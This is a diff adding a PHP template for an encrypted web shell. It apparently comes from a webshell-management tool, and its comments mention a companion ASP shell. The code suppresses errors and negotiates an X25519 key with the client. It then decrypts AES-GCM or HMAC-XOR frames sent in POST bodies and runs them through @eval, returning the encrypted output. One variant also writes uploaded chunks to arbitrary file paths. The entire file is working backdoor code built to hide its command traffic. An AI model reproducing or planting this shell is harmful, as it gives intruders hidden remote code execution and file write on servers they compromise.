@@ -1,0 +1,474 @@
+<?php
+@error_reporting(0);
+@ini_set('display_errors', '0');
+// X25519 协商：无需 bcmath/gmp 大数扩展（sodium 优先，缺失走纯 PHP 梯子）；
+// 密钥协商帧为 H2（32B 公钥），与 ASP 新壳共用同一协商（diag CURVE=x25519）。
+
+$GLOBALS['{{AS_DEBUG}}'] = '';
+[[if .Variant]]// ECDH_XOR：openssl 可选（没有就用 HMAC-SHA256 密钥流 XOR）；协商为 X25519，无大数扩展依赖。
+if (!function_exists('hash_hmac')) {
+[[else]]if (!extension_loaded('openssl') || !function_exists('hash_hmac')) {
+[[end]]    http_response_code(500);
+    exit;
+}
+// 预热：提前 register_shutdown_function 让会话目录即使在极端超时场景下也能释放锁。
+register_shutdown_function(function() {
+    if (!empty($GLOBALS['{{AS_SESS_DIR}}']) && is_dir($GLOBALS['{{AS_SESS_DIR}}'])) {
+        // 清理超过 300 秒未更新的过期会话文件, 避免堆积导致后续握手慢。
+        $lockName = '.{{AS_SESS_FILE_NAME}}-lock';
+        foreach (glob($GLOBALS['{{AS_SESS_DIR}}'] . '/.{{AS_SESS_FILE_NAME}}-*') as $f) {
+            if (basename($f) === $lockName) continue;
+            if (is_file($f) && (time() - filemtime($f)) > 300) {
+                @unlink($f);
+            }
+        }
+    }
+});
+
+function {{AS_RND}}($n) {
+    if (function_exists('random_bytes')) return random_bytes($n);
+    if (function_exists('openssl_random_pseudo_bytes')) {
+        $s = openssl_random_pseudo_bytes($n, $strong);
+[[if .Variant]]        if (is_string($s) && strlen($s) === $n) return $s;
+    }
+    // 无 openssl 时优先读系统随机源，避免用可预测的 mt_rand 生成 DH 私钥/nonce。
+    $fp = @fopen('/dev/urandom', 'rb');
+    if ($fp) {
+        $s = @fread($fp, $n);
+        @fclose($fp);
+[[end]]        if (is_string($s) && strlen($s) === $n) return $s;
+    }
+    $s = '';
+    for ($i = 0; $i < $n; $i++) $s .= chr(mt_rand(0, 255));
+    return $s;
+}
+
+{{X25519_CORE}}
+function {{AS_HKDF}}($ikm, $salt, $info, $len) {
+    $prk = hash_hmac('sha256', $ikm, $salt, true);
+    $t = '';
+    $okm = '';
+    for ($i = 1; strlen($okm) < $len; $i++) {
+        $t = hash_hmac('sha256', $t . $info . chr($i), $prk, true);
+        $okm .= $t;
+    }
+    return substr($okm, 0, $len);
+}
+
+function {{AS_GCM_NATIVE_OK}}() {
+    if (!defined('PHP_VERSION_ID') || PHP_VERSION_ID < 70100) return false;
+    $k = str_repeat('A', 32);
+    $iv = str_repeat('B', 12);
+    $tag = '';
+    $ct = @openssl_encrypt('payload', 'aes-256-gcm', $k, OPENSSL_RAW_DATA, $iv, $tag, 'aad', 16);
+    if (!is_string($ct) || strlen($ct) !== 7 || !is_string($tag) || strlen($tag) !== 16) return false;
+    return @openssl_decrypt($ct, 'aes-256-gcm', $k, OPENSSL_RAW_DATA, $iv, $tag, 'aad') === 'payload';
+}
+function {{AS_GCM_CTR_OK}}() {
+    $k = str_repeat('A', 32);
+    $iv = str_repeat('B', 16);
+    $ct = @openssl_encrypt('payload', 'aes-256-ctr', $k, OPENSSL_RAW_DATA, $iv);
+    $blk = @openssl_encrypt(str_repeat("\0", 16), 'aes-256-ecb', $k, OPENSSL_RAW_DATA | OPENSSL_ZERO_PADDING);
+    if (!is_string($ct) || strlen($ct) !== 7 || !is_string($blk) || strlen($blk) !== 16) return false;
+    return @openssl_encrypt($ct, 'aes-256-ctr', $k, OPENSSL_RAW_DATA, $iv) === 'payload';
+}
+
+function {{AS_XTIME}}($x) {
+    $out = '';
+    $carry = 0;
+    for ($i = 0; $i < 16; $i++) {
+        $b = ord($x[$i]);
+        $out .= chr(($b >> 1) | ($carry << 7));
+        $carry = $b & 1;
+    }
+    if ($carry) $out = chr(ord($out[0]) ^ 0xE1) . substr($out, 1);
+    return $out;
+}
+function {{AS_GXOR}}($a, $b) {
+    $o = '';
+    for ($i = 0; $i < 16; $i++) $o .= chr(ord($a[$i]) ^ ord($b[$i]));
+    return $o;
+}
+function {{AS_GMUL}}($x, $h) {
+    $z = str_repeat("\0", 16);
+    $v = $x;
+    for ($i = 0; $i < 16; $i++) {
+        $byte = ord($h[$i]);
+        for ($bit = 7; $bit >= 0; $bit--) {
+            if (($byte >> $bit) & 1) $z = {{AS_GXOR}}($z, $v);
+            $v = {{AS_XTIME}}($v);
+        }
+    }
+    return $z;
+}
+function {{AS_GHASH}}($h, $aad, $ct) {
+    $alen = strlen($aad);
+    $clen = strlen($ct);
+    $buf = $aad . str_repeat("\0", (16 - ($alen % 16)) % 16)
+         . $ct  . str_repeat("\0", (16 - ($clen % 16)) % 16);
+    $abits = $alen * 8;
+    $cbits = $clen * 8;
+    $buf .= pack('N', (int) ($abits / 4294967296)) . pack('N', $abits % 4294967296);
+    $buf .= pack('N', (int) ($cbits / 4294967296)) . pack('N', $cbits % 4294967296);
+    $y = str_repeat("\0", 16);
+    for ($i = 0; $i < strlen($buf); $i += 16) {
+        $y = {{AS_GMUL}}({{AS_GXOR}}($y, substr($buf, $i, 16)), $h);
+    }
+    return $y;
+}
+function {{AS_CTR_ENCRYPT}}($key, $icb, $data) {
+    $ct = @openssl_encrypt($data, 'aes-256-ctr', $key, OPENSSL_RAW_DATA, $icb);
+    return is_string($ct) ? $ct : false;
+}
+function {{AS_ECB_BLOCK}}($key, $block) {
+    $o = @openssl_encrypt($block, 'aes-256-ecb', $key, OPENSSL_RAW_DATA | OPENSSL_ZERO_PADDING);
+    return (is_string($o) && strlen($o) === 16) ? $o : false;
+}
+
+function {{AS_GCM_ENCRYPT}}($key, $nonce, $aad, $plain) {
+[[if .Variant]]    if ($GLOBALS['{{AS_GCM_MODE}}'] === 'xor') {
+        return {{AS_XOR_SEAL}}($key, $nonce, $aad, $plain);
+    }
+[[end]]    if ($GLOBALS['{{AS_GCM_MODE}}'] === 'native') {
+        $tag = '';
+        $ct = @openssl_encrypt($plain, 'aes-256-gcm', $key, OPENSSL_RAW_DATA, $nonce, $tag, $aad, 16);
+        if (!is_string($ct) || !is_string($tag) || strlen($tag) !== 16) return false;
+        return $ct . $tag;
+    }
+    $j0 = $nonce . "\0\0\0\1";
+    $n0 = unpack('N', substr($j0, 12, 4));
+    $icb = substr($j0, 0, 12) . pack('N', ($n0[1] + 1) & 0xFFFFFFFF);
+    $ct = {{AS_CTR_ENCRYPT}}($key, $icb, $plain);
+    if ($ct === false) return false;
+    $h = {{AS_ECB_BLOCK}}($key, str_repeat("\0", 16));
+    $ej0 = {{AS_ECB_BLOCK}}($key, $j0);
+    if ($h === false || $ej0 === false) return false;
+    return $ct . {{AS_GXOR}}({{AS_GHASH}}($h, $aad, $ct), $ej0);
+}
+function {{AS_GCM_DECRYPT}}($key, $nonce, $aad, $body) {
+[[if .Variant]]    if ($GLOBALS['{{AS_GCM_MODE}}'] === 'xor') {
+        return {{AS_XOR_OPEN}}($key, $nonce, $aad, $body);
+    }
+[[end]]    if (!is_string($body) || strlen($body) < 16) return false;
+    $ct = substr($body, 0, -16);
+    $tag = substr($body, -16);
+    if ($GLOBALS['{{AS_GCM_MODE}}'] === 'native') {
+        return @openssl_decrypt($ct, 'aes-256-gcm', $key, OPENSSL_RAW_DATA, $nonce, $tag, $aad);
+    }
+    $j0 = $nonce . "\0\0\0\1";
+    $n0 = unpack('N', substr($j0, 12, 4));
+    $icb = substr($j0, 0, 12) . pack('N', ($n0[1] + 1) & 0xFFFFFFFF);
+    $h = {{AS_ECB_BLOCK}}($key, str_repeat("\0", 16));
+    $ej0 = {{AS_ECB_BLOCK}}($key, $j0);
+    if ($h === false || $ej0 === false) return false;
+    $want = {{AS_GXOR}}({{AS_GHASH}}($h, $aad, $ct), $ej0);
+    if (!{{AS_CTIME_EQ}}($tag, $want)) return false;
+    return {{AS_CTR_ENCRYPT}}($key, $icb, $ct);
+}
+[[if .Variant]]function {{AS_XOR_SEAL}}($key, $nonce, $aad, $plain) {
+    $ek = hash_hmac('sha256', 'aspa-xor-enc', $key, true);
+    $mk = hash_hmac('sha256', 'aspa-xor-mac', $key, true);
+    $ct = '';
+    $n = strlen($plain);
+    for ($i = 0; $i < $n; $i += 32) {
+        $ks = hash_hmac('sha256', $nonce . pack('N', (int) ($i / 32)), $ek, true);
+        $blk = substr($plain, $i, 32);
+        $o = '';
+        for ($j = 0; $j < strlen($blk); $j++) $o .= chr(ord($blk[$j]) ^ ord($ks[$j]));
+        $ct .= $o;
+    }
+    return $ct . substr(hash_hmac('sha256', $aad . $nonce . $ct, $mk, true), 0, 16);
+}
+function {{AS_XOR_OPEN}}($key, $nonce, $aad, $body) {
+    if (!is_string($body) || strlen($body) < 16) return false;
+    $ct = substr($body, 0, -16);
+    $tag = substr($body, -16);
+    $mk = hash_hmac('sha256', 'aspa-xor-mac', $key, true);
+    $want = substr(hash_hmac('sha256', $aad . $nonce . $ct, $mk, true), 0, 16);
+    if (!{{AS_CTIME_EQ}}($tag, $want)) return false;
+    $ek = hash_hmac('sha256', 'aspa-xor-enc', $key, true);
+    $pt = '';
+    $n = strlen($ct);
+    for ($i = 0; $i < $n; $i += 32) {
+        $ks = hash_hmac('sha256', $nonce . pack('N', (int) ($i / 32)), $ek, true);
+        $blk = substr($ct, $i, 32);
+        $o = '';
+        for ($j = 0; $j < strlen($blk); $j++) $o .= chr(ord($blk[$j]) ^ ord($ks[$j]));
+        $pt .= $o;
+    }
+    return $pt;
+}
+[[end]]function {{AS_CTIME_EQ}}($a, $b) {
+    if (!is_string($a) || !is_string($b) || strlen($a) !== strlen($b)) return false;
+    if (function_exists('hash_equals')) return hash_equals($a, $b);
+    $d = 0;
+    for ($i = 0; $i < strlen($a); $i++) $d |= ord($a[$i]) ^ ord($b[$i]);
+    return $d === 0;
+}
+
+function {{AS_GCM_BOOT}}() {
+[[if .Variant]]    // openssl 不存在时不能调用 openssl_*（未定义函数是 Fatal error，@ 挡不住）。
+    if (function_exists('openssl_encrypt')) {
+        if ({{AS_GCM_NATIVE_OK}}()) { $GLOBALS['{{AS_GCM_MODE}}'] = 'native'; return; }
+        if ({{AS_GCM_CTR_OK}}())    { $GLOBALS['{{AS_GCM_MODE}}'] = 'ctr';    return; }
+    }
+    $GLOBALS['{{AS_GCM_MODE}}'] = 'xor';
+[[else]]    if ({{AS_GCM_NATIVE_OK}}()) { $GLOBALS['{{AS_GCM_MODE}}'] = 'native'; return; }
+    if ({{AS_GCM_CTR_OK}}())    { $GLOBALS['{{AS_GCM_MODE}}'] = 'ctr';    return; }
+    http_response_code(500);
+    exit;
+[[end]]}
+
+{{AS_GCM_BOOT}}();
+
+$GLOBALS['{{AS_SESS_DIR}}'] = sys_get_temp_dir() . '/{{AS_SESS_DIR_NAME}}';
+@mkdir($GLOBALS['{{AS_SESS_DIR}}'], 0700, true);
+[[if .Variant]][[else]]
+// Native bulk upload: register('U2')/close('U3') plaintext frames are intercepted
+// before eval; chunks arrive as raw AES-CBC+HMAC POSTs (?u=token&o=offset).
+function aspBkQ($p) {
+    return is_string($p) && strlen($p) >= 34 && $p[0] === 'U' && ($p[1] === '2' || $p[1] === '3');
+}
+function aspBkState($t) {
+    return $GLOBALS['{{AS_SESS_DIR}}'] . '/.{{AS_SESS_FILE_NAME}}-u' . $t;
+}
+function aspBkDo($p) {
+    $mode = $p[1];
+    $t = substr($p, 2, 32);
+    if (!preg_match('/^[0-9a-f]{32}$/', $t)) return 'ERR:TOKEN';
+    $sf = aspBkState($t);
+    if ($mode === '3') {
+        $raw = @file_get_contents($sf);
+        @unlink($sf);
+        if (!is_string($raw)) return 'ERR:NOTOKEN';
+        $st = @json_decode($raw, true);
+        if (!is_array($st) || !isset($st['path'])) return 'ERR:STATE';
+        $sz = @filesize($st['path']);
+        return "OK\t" . ($sz === false ? 0 : $sz);
+    }
+    if (strlen($p) < 99) return 'ERR:SHORT';
+    $ek = substr($p, 34, 32);
+    $mk = substr($p, 66, 32);
+    $nul = strpos($p, "\0", 98);
+    if ($nul === false || $nul === 98) return 'ERR:PATH';
+    $path = substr($p, 98, $nul - 98);
+    if (@file_put_contents($path, '') === false) return 'ERR:CREATE';
+    if (@file_put_contents($sf, json_encode(array('ek' => bin2hex($ek), 'mk' => bin2hex($mk), 'path' => $path)), LOCK_EX) === false) return 'ERR:STATE';
+    @chmod($sf, 0600);
+    return 'OK';
+}
+function aspBkPost() {
+    header('Content-Type: text/plain');
+    $t = (string) $_GET['u'];
+    if (!preg_match('/^[0-9a-f]{32}$/', $t)) { http_response_code(400); exit; }
+    $raw = @file_get_contents(aspBkState($t));
+    if (!is_string($raw)) { http_response_code(404); exit; }
+    $st = @json_decode($raw, true);
+    if (!is_array($st) || !isset($st['ek'], $st['mk'], $st['path'])) { http_response_code(500); exit; }
+    $body = file_get_contents('php://input');
+    if (!is_string($body) || strlen($body) < 52) { echo 'ERR:BODY'; exit; }
+    $calc = hash_hmac('sha256', substr($body, 0, strlen($body) - 32), hex2bin($st['mk']), true);
+    if (!{{AS_CTIME_EQ}}($calc, substr($body, -32))) { echo 'ERR:MAC'; exit; }
+    $iv = substr($body, 0, 16);
+    $plen = unpack('N', substr($body, 16, 4))[1];
+    $ct = substr($body, 20, strlen($body) - 52);
+    $plain = @openssl_decrypt($ct, 'aes-256-cbc', hex2bin($st['ek']), OPENSSL_RAW_DATA, $iv);
+    if (!is_string($plain) || strlen($plain) !== $plen) { echo 'ERR:DEC'; exit; }
+    clearstatcache(true, $st['path']);
+    $cur = @filesize($st['path']);
+    if ($cur === false) $cur = 0;
+    if (isset($_GET['o']) && (int) $_GET['o'] !== $cur) { echo 'ERR_OFF:' . $cur; exit; }
+    if (@file_put_contents($st['path'], $plain, FILE_APPEND | LOCK_EX) === false) { echo 'ERR:WRITE'; exit; }
+    echo "OK\t" . ($cur + $plen);
+    exit;
+}
+[[end]]
+function {{AS_SESS_PATH}}($sid_hex) {
+    if (!preg_match('/^[0-9a-f]{32}$/', $sid_hex)) return null;
+    return $GLOBALS['{{AS_SESS_DIR}}'] . '/.{{AS_SESS_FILE_NAME}}-' . $sid_hex;
+}
+function {{AS_SESS_GET}}($sid_hex) {
+    $p = {{AS_SESS_PATH}}($sid_hex);
+    if ($p === null || !file_exists($p)) return null;
+    $raw = @file_get_contents($p);
+    if ($raw === false) return null;
+    $rec = @unserialize($raw);
+    if (!is_array($rec) || !isset($rec['k'], $rec['hmac'])) return null;
+    if (!isset($rec['last_seen']) || (time() - (int) $rec['last_seen']) > 300) {
+        @unlink($p);
+        return null;
+    }
+    return $rec;
+}
+function {{AS_SESS_PUT}}($sid_hex, $rec) {
+    $p = {{AS_SESS_PATH}}($sid_hex);
+    if ($p === null) {
+        $GLOBALS['{{AS_DEBUG}}'] = 'put_fail:path_null';
+        return;
+    }
+    $dir = $GLOBALS['{{AS_SESS_DIR}}'];
+    $data = serialize($rec);
+    // 互斥锁必须落在【另一个文件】上. 老实现先 fopen($p) + flock($p, LOCK_EX), 再
+    // file_put_contents($p, ..., LOCK_EX) —— 同一进程对同一文件的第二次独占加锁,
+    // 两个平台都会自锁死:
+    //   Windows: flock 走 LockFileEx 强制锁, 同进程第二个句柄请求 LOCK_EX 直接永久阻塞;
+    //   Linux  : flock 按 open file description 计数, 第二个句柄同样永久阻塞.
+    // 表现就是握手算完 (keygen/ECDH/GCM 都好了) 但 HTTP 永不返回, 客户端一直读到超时。
+    // 现在锁 .word-lock, 写 .word-<sid> —— 不再自己等自己, LOCK_EX 仍保证别家进程读不到半截文件。
+    $lfp = @fopen($dir . '/.{{AS_SESS_FILE_NAME}}-lock', 'c');
+    if ($lfp !== false) @flock($lfp, LOCK_EX);
+    // 互斥：删除所有已有会话文件（保留当前文件，避免误删）
+    $deleted = 0;
+    $entries = @scandir($dir);
+    if ($entries !== false) {
+        foreach ($entries as $e) {
+            if (preg_match('/^\.{{AS_SESS_FILE_NAME}}-[0-9a-f]{32}$/', $e) && $e !== basename($p)) {
+                if (@unlink($dir . '/' . $e)) $deleted++;
+            }
+        }
+    }
+    $r = @file_put_contents($p, $data, LOCK_EX);
+    if ($lfp !== false) {
+        @flock($lfp, LOCK_UN);
+        @fclose($lfp);
+    }
+    // file_put_contents 返回写入字节数, 与 $data 长度比对即可判断整段落盘,
+    // 不用再 stat 一次(stat 缓存 + 并发 unlink 都会让 file_exists/filesize 结果不可信)。
+    $written = ($r !== false && $r === strlen($data));
+    $GLOBALS['{{AS_DEBUG}}'] = "put_ok:deleted=$deleted:written=" . ($written ? 'yes' : 'no') . ":size=" . ($r !== false ? $r : 'fail');
+    // 复用会话后每条命令都会走这里, 只在落盘失败时记日志, 避免刷爆 error_log.
+    if (!$written) {
+        error_log("[AS_ECDH] AS_SESS_PUT FAILED sid=$sid_hex deleted=$deleted path=$p size=" . ($r !== false ? $r : 'fail'));
+    }
+}
+function {{AS_SID_NEW}}() { return bin2hex({{AS_RND}}(16)); }
+function {{AS_AAD_OF}}($sid_hex) {
+    return pack('H*', $sid_hex);
+}
+
+function {{AS_EMIT}}($frame) {
+    @ini_set('output_buffering', '0');
+    @ini_set('implicit_flush', '1');
+    while (ob_get_level() > 0) { @ob_end_clean(); }
+    header('Content-Type: application/octet-stream');
+    header('Connection: close');
+    header('X-Accel-Buffering: no');
+    header('Cache-Control: no-store');
+    echo $frame . "\n";
+    @flush();
+    exit;
+}
+
+${{AS_HMAC_VAR}} = '{{HMAC_KEY_B64}}';
+
+try {
+${{AS_HMAC_KEY}} = base64_decode(${{AS_HMAC_VAR}}, true);
+if (!is_string(${{AS_HMAC_KEY}}) || strlen(${{AS_HMAC_KEY}}) !== 32) {
+    http_response_code(500);
+    exit;
+}
+
+if (isset($_GET['aspdbg']) && $_GET['aspdbg'] === '1') {
+    header('Content-Type: text/plain');
+[[if .Variant]]    echo 'CIPHER=' . ($GLOBALS['{{AS_GCM_MODE}}'] === 'xor' ? 'xor' : 'openssl') . "\n";
+[[end]]    echo 'CURVE=x25519' . "\n";
+[[if .Variant]][[else]]    echo 'UPLOAD=raw2' . "\n";
+[[end]]    exit;
+}
+
+[[if .Variant]][[else]]if (isset($_GET['u'])) { aspBkPost(); }
+[[end]]${{AS_RAW}} = file_get_contents('php://input');
+${{AS_BODY}} = base64_decode(${{AS_RAW}}, true);
+if (!is_string(${{AS_BODY}}) || strlen(${{AS_BODY}}) < 2) {
+    http_response_code(400);
+    exit;
+}
+${{AS_MAGIC}} = substr(${{AS_BODY}}, 0, 2);
+${{AS_PAYLOAD}} = substr(${{AS_BODY}}, 2);
+
+if (${{AS_MAGIC}} === 'H2') {
+    if (strlen(${{AS_PAYLOAD}}) !== 32) { http_response_code(400); exit; }
+
+    ${{AS_SK}} = {{AS_RND}}(32);
+    ${{AS_SERVER_PK}} = x25519_pub(${{AS_SK}});
+    ${{AS_ZBYTES}} = x25519_shared(${{AS_SK}}, ${{AS_PAYLOAD}});
+    if (!is_string(${{AS_ZBYTES}})) { http_response_code(400); exit; }
+
+    ${{AS_SID}} = {{AS_SID_NEW}}();
+    ${{AS_AAD}} = {{AS_AAD_OF}}(${{AS_SID}});
+    ${{AS_K}} = {{AS_HKDF}}(${{AS_ZBYTES}}, ${{AS_AAD}}, 'aspartame-v2', 32);
+
+    ${{AS_NONCE}} = {{AS_RND}}(12);
+    ${{AS_CT}} = {{AS_GCM_ENCRYPT}}(${{AS_K}}, ${{AS_NONCE}}, ${{AS_AAD}}, 'OK');
+    if (!is_string(${{AS_CT}}) || strlen(${{AS_CT}}) < 16) {
+        http_response_code(500);
+        exit;
+    }
+
+    {{AS_SESS_PUT}}(${{AS_SID}}, array(
+        'k' => ${{AS_K}},
+        'hmac' => ${{AS_HMAC_KEY}},
+        'last_seen' => time(),
+        'uses' => 0,
+        'nonces' => array(),
+    ));
+
+    {{AS_EMIT}}(base64_encode('OK' . ${{AS_SERVER_PK}} . ${{AS_SID}} . ${{AS_NONCE}} . ${{AS_CT}}));
+}
+
+if (${{AS_MAGIC}} === 'C0') {
+    if (strlen(${{AS_PAYLOAD}}) < 32 + 12 + 16) { http_response_code(400); exit; }
+    ${{AS_SID}} = substr(${{AS_PAYLOAD}}, 0, 32);
+    if (!preg_match('/^[0-9a-f]{32}$/', ${{AS_SID}})) { http_response_code(400); exit; }
+    ${{AS_REC}} = {{AS_SESS_GET}}(${{AS_SID}});
+    if (${{AS_REC}} === null) { http_response_code(440); exit; }
+
+    ${{AS_AAD}} = {{AS_AAD_OF}}(${{AS_SID}});
+    ${{AS_K}} = ${{AS_REC}}['k'];
+    ${{AS_NONCE}} = substr(${{AS_PAYLOAD}}, 32, 12);
+    // nonce 防重放: GCM 安全性要求 (K, nonce) 永不复用. 可复用会话下同一 K 会被
+    // 多条命令使用, 因此必须在服务端记录已用 nonce; 重放直接 409 (客户端会换
+    // nonce 原会话重试, 不重握手).
+    ${{AS_NHEX}} = bin2hex(${{AS_NONCE}});
+    ${{AS_NSEEN}} = (isset(${{AS_REC}}['nonces']) && is_array(${{AS_REC}}['nonces'])) ? ${{AS_REC}}['nonces'] : array();
+    if (in_array(${{AS_NHEX}}, ${{AS_NSEEN}}, true)) { http_response_code(409); exit; }
+    ${{AS_NSEEN}}[] = ${{AS_NHEX}};
+    if (count(${{AS_NSEEN}}) > 128) ${{AS_NSEEN}} = array_slice(${{AS_NSEEN}}, -128);
+    ${{AS_REC}}['nonces'] = ${{AS_NSEEN}};
+    ${{AS_ENC}} = substr(${{AS_PAYLOAD}}, 44);
+    ${{AS_PLAIN}} = {{AS_GCM_DECRYPT}}(${{AS_K}}, ${{AS_NONCE}}, ${{AS_AAD}}, ${{AS_ENC}});
+    if (!is_string(${{AS_PLAIN}})) { http_response_code(400); exit; }
+
+    @ob_start();
+[[if .Variant]]    @eval(${{AS_PLAIN}});
+[[else]]    if (aspBkQ(${{AS_PLAIN}})) { echo aspBkDo(${{AS_PLAIN}}); } else { @eval(${{AS_PLAIN}}); }
+[[end]]    ${{AS_OUT}} = @ob_get_clean();
+    if (${{AS_OUT}} === false) ${{AS_OUT}} = '';
+
+    ${{AS_TAG}} = hash_hmac('sha256', ${{AS_AAD}} . ${{AS_OUT}}, ${{AS_HMAC_KEY}}, true);
+    ${{AS_NONCE2}} = {{AS_RND}}(12);
+    ${{AS_ENC2}} = {{AS_GCM_ENCRYPT}}(${{AS_K}}, ${{AS_NONCE2}}, ${{AS_AAD}}, ${{AS_OUT}} . ${{AS_TAG}});
+    if (!is_string(${{AS_ENC2}}) || strlen(${{AS_ENC2}}) < 16) {
+        http_response_code(500);
+        exit;
+    }
+    // 会话复用(相对老版单次会话的关键差异): 命令成功后【不删】会话文件, 只刷新
+    // last_seen / uses. 老版每条命令都逼客户端重新握手, bcmath 环境下每次多 ~400ms.
+    // uses 达到上限后删除记录, 下一次请求自然走 440 → 客户端自动重握手换新会话.
+    ${{AS_REC}}['uses'] = (isset(${{AS_REC}}['uses']) ? (int) ${{AS_REC}}['uses'] : 0) + 1;
+    ${{AS_REC}}['last_seen'] = time();
+    if (${{AS_REC}}['uses'] >= 64) {
+        @unlink({{AS_SESS_PATH}}(${{AS_SID}}));
+    } else {
+        {{AS_SESS_PUT}}(${{AS_SID}}, ${{AS_REC}});
+    }
+    {{AS_EMIT}}(base64_encode('C1' . ${{AS_NONCE2}} . ${{AS_ENC2}}));
+}
+
+http_response_code(404);
+
+} catch (Throwable ${{AS_E}}) {
+    if (!headers_sent()) http_response_code(500);
+} catch (Exception ${{AS_E}}) {
+    if (!headers_sent()) http_response_code(500);
+}
